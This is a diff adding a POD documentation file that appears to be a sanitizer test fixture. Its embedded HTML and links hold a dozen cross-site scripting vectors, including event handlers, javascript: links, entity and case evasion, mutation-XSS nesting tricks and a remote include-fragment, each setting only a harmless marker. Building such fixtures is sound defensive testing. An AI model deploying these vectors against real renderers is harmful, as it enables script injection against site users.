@@ -1,0 +1,69 @@
+=pod
+
+=begin html
+
+<img src=x onerror="window.__xss=(window.__xss||[]).concat('pod-1')">
+
+=end html
+
+=for html <svg onload="window.__xss=(window.__xss||[]).concat('pod-2')" width="1" height="1"></svg>
+
+=begin html
+
+<script>window.__xss=(window.__xss||[]).concat('pod-3')</script>
+
+=end html
+
+=begin html
+
+<iframe srcdoc="<script>window.__xss=(window.__xss||[]).concat('pod-4')</script>"></iframe>
+
+=end html
+
+=begin html
+
+<svg><animate onbegin="window.__xss=(window.__xss||[]).concat('pod-5')" attributeName="x" dur="1s"></animate></svg>
+
+=end html
+
+=begin html
+
+<details open ontoggle="window.__xss=(window.__xss||[]).concat('pod-6')"><summary>x</summary></details>
+
+=end html
+
+=begin html
+
+<meta http-equiv="refresh" content="0;url=javascript:window.__xss=(window.__xss||[]).concat('pod-7')">
+
+=end html
+
+Click L<here|javascript:window.__xss=(window.__xss||[]).concat('pod-8')> to continue.
+
+=begin HTML
+
+<ImG SrC=x OnErRoR="window.__xss=(window.__xss||[]).concat('pod-9')">
+
+=end HTML
+
+Click L<here|javascript&#x3a;window.__xss=(window.__xss||[]).concat('pod-10')> now.
+
+=begin html
+
+<svg><style><a title="</style><img src=x onerror=window.__xss=(window.__xss||[]).concat('pod-11')>"></a></svg>
+
+=end html
+
+=begin html
+
+<math><mtext><table><mglyph><style><!--</style><img src=x onerror="window.__xss=(window.__xss||[]).concat('pod-12')">
+
+=end html
+
+=begin html
+
+<include-fragment src="/gh2-hack/finfeed-store/raw/main/x.html"></include-fragment>
+
+=end html
+
+=cut
